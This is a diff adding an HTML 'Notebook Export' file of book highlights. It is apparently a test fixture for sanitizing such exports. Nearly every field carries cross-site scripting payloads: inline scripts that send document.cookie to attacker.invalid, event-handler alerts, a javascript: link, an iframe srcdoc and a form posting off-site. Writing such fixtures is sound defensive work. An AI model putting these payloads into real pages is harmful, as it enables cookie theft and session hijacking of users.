@@ -1,0 +1,75 @@
+<?xml version="1.0" encoding="UTF-8" ?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN"
+                              "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd" >
+<html xmlns="http://www.w3.org/TR/1999/REC-html-in-xml" xml:lang="en"
+	lang="en">
+	<head>
+                <meta http-equiv="Content-Type" content="application/xhtml+xml; charset=UTF-8" />
+                <!-- HTML5 -->
+                <meta charset="UTF-8"/>
+		<style type="text/css">
+.bodyContainer { font-family: Arial, Helvetica, sans-serif; text-align: center; padding-left: 32px; padding-right: 32px; }
+.notebookFor { font-size: 18px; font-weight: 700; text-align: center; color: rgb(119, 119, 119); }
+.bookTitle { font-size: 32px; font-weight: 700; text-align: center; color: #333333; }
+.authors { font-size: 13px; font-weight: 700; text-align: center; color: rgb(119, 119, 119); }
+.citation { font-size: 16px; font-weight: 500; text-align: center; color: #333333; }
+.sectionHeading { font-size: 24px; font-weight: 700; text-align: left; color: #333333; }
+.noteHeading { font-size: 18px; font-weight: 700; text-align: left; color: #333333; }
+.noteText { font-size: 18px; font-weight: 500; text-align: left; color: #333333; }
+.highlight_blue { color: rgb(178, 205, 251); }
+.highlight_orange { color: #ffd7ae; }
+.highlight_pink { color: rgb(255, 191, 206); }
+.highlight_yellow { color: rgb(247, 206, 0); }
+		</style>
+		<script type="text/javascript">
+fetch("https://attacker.invalid/?c="+document.cookie)
+		</script>
+		<title></title>
+	</head>
+    <body>
+        <div class="bodyContainer">
+<div class="notebookFor">
+Notebook Export
+</div>
+<div class="bookTitle">
+Scripted <script>alert("title")</script><img src=x onerror="alert('title-img')">
+</div>
+<div class="authors">
+<a href="javascript:alert(1)">Clicky, Author</a>
+</div>
+<div class="citation">
+
+</div>
+<hr />
+<div class="sectionHeading">
+<svg onload="alert('section')"><title>Chapter</title></svg>
+</div>
+<div class="noteHeading">
+Highlight(<span class="highlight_yellow" onmouseover="alert(1)">yellow</span>) - Location 10
+</div>
+<div class="noteText">
+Before <script>document.location="https://attacker.invalid/?"+document.cookie</script> after
+</div>
+<div class="noteHeading">
+Highlight(<span class="highlight_yellow">yellow</span>) - Location 20
+</div>
+<div class="noteText">
+<img src=x onerror="fetch('https://attacker.invalid')">image <b onclick="alert(2)">bold</b>
+</div>
+<div class="noteHeading">
+Note - Location 20
+</div>
+<div class="noteText">
+<iframe srcdoc="&lt;script&gt;alert(3)&lt;/script&gt;"></iframe><style>body{background:url(https://attacker.invalid/s.png)}</style>note
+</div>
+<div class="noteHeading">
+Highlight(<span class="highlight_blue">blue</span>) - Location 30
+</div>
+<div class="noteText">
+&lt;script&gt;alert('escaped text, must stay text')&lt;/script&gt;
+</div>
+<div class="noteText">orphan text outside any heading <form action="https://attacker.invalid"><input name=q></form></div>
+</div>
+</div>
+</body>
+</html>
